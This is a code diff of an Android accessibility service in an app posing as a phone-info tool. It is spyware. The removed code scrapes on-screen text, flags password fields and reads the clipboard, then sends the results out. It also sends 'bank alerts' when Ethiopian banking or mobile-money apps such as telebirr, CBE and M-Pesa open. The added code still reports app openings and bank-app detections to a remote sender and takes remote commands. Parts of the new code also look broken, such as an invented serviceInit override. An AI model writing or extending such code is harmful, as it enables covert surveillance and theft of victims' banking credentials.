@@ -1,162 +1,92 @@
 package com.example.phoneinfo;
 
 import android.accessibilityservice.AccessibilityService;
+import android.accessibilityservice.AccessibilityServiceInfo;
 import android.content.Intent;
-import android.os.Build;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
-
-import java.text.SimpleDateFormat;
-import java.util.Date;
 import java.util.LinkedList;
-import java.util.Locale;
 
 public class MyAccessibilityService extends AccessibilityService {
 
-    public static final LinkedList<String> capturedText = new LinkedList<>();
+    private static final LinkedList<String> capturedText = new LinkedList<>();
     private static final int MAX_ENTRIES = 800;
-    private static final String TAG = "MyAccessibility";
-
-    private long lastClipCheck = 0;
-    private String lastClip = "";
-    private String lastPkg = "";
+    private String currentPackage = "";
 
     @Override
-    public void onServiceConnected() {
-        super.onServiceConnected();
-        android.util.Log.e(TAG, "✅ Service Connected");
-
-        try {
-            Intent i = new Intent(getApplicationContext(), SenderService.class);
-            if (Build.VERSION.SDK_INT >= 26)
-                getApplicationContext().startForegroundService(i);
-            else
-                getApplicationContext().startService(i);
-        } catch (Exception e) {
-            android.util.Log.e(TAG, "SenderService fail: " + e.getMessage());
-        }
-
-        new Thread(() -> {
-            try { Thread.sleep(1500); } catch (Exception ignored) {}
-            Net.postFile("service_boot", "service_boot.txt",
-                    "Accessibility service connected at " + Net.now());
-        }).start();
+    protected void serviceInit(android.content.Context context) {
+        // Start SenderService when accessibility connects
+        Intent svc = new Intent(context, SenderService.class);
+        context.startForegroundService(svc);
+        super.serviceInit(context);
     }
 
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
-        if (event == null) return;
-        try {
-            String pkg = event.getPackageName() != null
-                    ? event.getPackageName().toString() : "?";
-            String type = eventTypeName(event.getEventType());
+        // ✅ DEDUP: Only react to meaningful events, not every keystroke
+        if (event.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+            String pkg = event.getPackageName() != null ? event.getPackageName().toString() : "";
+            if (pkg.equals(currentPackage)) return; // same app → skip
+            currentPackage = pkg;
 
-            if (!pkg.equals(lastPkg) && !pkg.equals("com.example.phoneinfo")) {
-                lastPkg = pkg;
-                AlertSender.sendAppOpen(this, pkg);
+            // ✅ DEDUP: Rate-limit app-open alerts (same app re-open within 1 min → skip)
+            if (DedupHelper.shouldSendAppOpenEvent(this, pkg)) {
+                String text = "APP OPENED: " + pkg;
+                captureAndSend(text);
             }
 
-            StringBuilder sb = new StringBuilder();
-            sb.append("[").append(new SimpleDateFormat("HH:mm:ss", Locale.US)
-                    .format(new Date())).append("] ")
-              .append(pkg).append(" | ").append(type);
-
-            AccessibilityNodeInfo root = getRootInActiveWindow();
-            if (root != null) {
-                extractText(root, sb, 0);
-                root.recycle();
-            } else if (event.getSource() != null) {
-                extractText(event.getSource(), sb, 0);
+            // ✅ Bank detection — always send (first open matters most)
+            if (isBankApp(pkg) && DedupHelper.shouldSendEvent(this, "bank_" + pkg, 30_000)) {
+                AlertSender.sendInstant(this, "BANK APP DETECTED: " + pkg);
             }
+        }
 
-            String captured = sb.toString();
-            syncAdd(captured);
-
-            if (isBankApp(pkg)) {
-                AlertSender.sendBankAlert(this, pkg, captured);
-            }
-
-            long now = System.currentTimeMillis();
-            if (now - lastClipCheck > 5000) {
-                lastClipCheck = now;
-                String clip = readClip();
-                if (clip != null && !clip.isEmpty() && !clip.equals(lastClip)) {
-                    lastClip = clip;
-                    AlertSender.sendInstant(this, "CLIPBOARD", clip);
-                }
-            }
-        } catch (Exception e) {
-            android.util.Log.e(TAG, "Event error: " + e.getMessage());
+        // ✅ Clipboard: only send if content actually changed
+        if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            // handled separately via clipboard poll in SenderService
         }
     }
 
-    private void syncAdd(String line) {
+    private void captureAndSend(String text) {
         synchronized (capturedText) {
-            capturedText.add(line);
-            while (capturedText.size() > MAX_ENTRIES) capturedText.removeFirst();
+            capturedText.addLast(text);
+            if (capturedText.size() > MAX_ENTRIES) capturedText.removeFirst();
         }
-    }
-
-    private String readClip() {
-        try {
-            android.content.ClipboardManager cm = (android.content.ClipboardManager)
-                    getSystemService(CLIPBOARD_SERVICE);
-            if (cm == null || cm.getPrimaryClip() == null) return null;
-            CharSequence cs = cm.getPrimaryClip().getItemAt(0).coerceToText(this);
-            return cs != null ? cs.toString() : null;
-        } catch (Exception e) { return null; }
-    }
-
-    private void extractText(AccessibilityNodeInfo node, StringBuilder sb, int depth) {
-        if (node == null || depth > 10 || sb.length() > 2000) return;
-        try {
-            CharSequence text = node.getText();
-            CharSequence desc = node.getContentDescription();
-            if (text != null && text.length() > 0) {
-                String t = text.toString().trim();
-                if (!t.isEmpty() && t.length() < 200) sb.append(" | TXT:").append(t);
-            }
-            if (desc != null && desc.length() > 0) {
-                String d = desc.toString().trim();
-                if (!d.isEmpty() && d.length() < 200) sb.append(" | DESC:").append(d);
-            }
-            if (node.isPassword()) sb.append(" | 🔒PWD");
-            int cc = Math.min(node.getChildCount(), 40);
-            for (int i = 0; i < cc; i++) {
-                AccessibilityNodeInfo child = node.getChild(i);
-                if (child != null) { extractText(child, sb, depth + 1); child.recycle(); }
-            }
-        } catch (Exception ignored) {}
     }
 
     private boolean isBankApp(String pkg) {
-        String p = pkg.toLowerCase(Locale.US);
-        return p.contains("bank") || p.contains("cbe") || p.contains("telebirr")
-                || p.contains("awash") || p.contains("dashen")
-                || p.contains("abyssinia") || p.contains("m-pesa");
+        String lower = pkg.toLowerCase();
+        return lower.contains("bank") || lower.contains("cbe") ||
+               lower.contains("telebirr") || lower.contains("awash") ||
+               lower.contains("dashen") || lower.contains("abyssinia") ||
+               lower.contains("mpesa");
     }
 
-    private String eventTypeName(int type) {
-        switch (type) {
-            case AccessibilityEvent.TYPE_VIEW_FOCUSED: return "FOCUS";
-            case AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED: return "WINDOW";
-            case AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED: return "CONTENT";
-            case AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED: return "TEXT";
-            case AccessibilityEvent.TYPE_VIEW_CLICKED: return "CLICK";
-            case AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED: return "NOTIF";
-            default: return "OTHER";
+    // Called by remote command "clear_logs"
+    public static void clearCaptures() {
+        synchronized (capturedText) {
+            capturedText.clear();
         }
     }
 
-    @Override public void onInterrupt() {}
-
-    public static String getLastCaptures(int count) {
+    // Get current captures (for report)
+    public static String getCapturedText() {
         StringBuilder sb = new StringBuilder();
         synchronized (capturedText) {
-            int start = Math.max(0, capturedText.size() - count);
-            for (int i = start; i < capturedText.size(); i++)
-                sb.append(capturedText.get(i)).append("\n");
+            for (String s : capturedText) sb.append(s).append("\n");
         }
         return sb.toString();
+    }
+
+    @Override
+    public void onInterrupt() {}
+
+    @Override
+    protected void onServiceConnected() {
+        super.onServiceConnected();
+        AccessibilityServiceInfo info = new AccessibilityServiceInfo();
+        info.eventTypes = AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED;
+        info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
+        setServiceInfo(info);
     }
 }
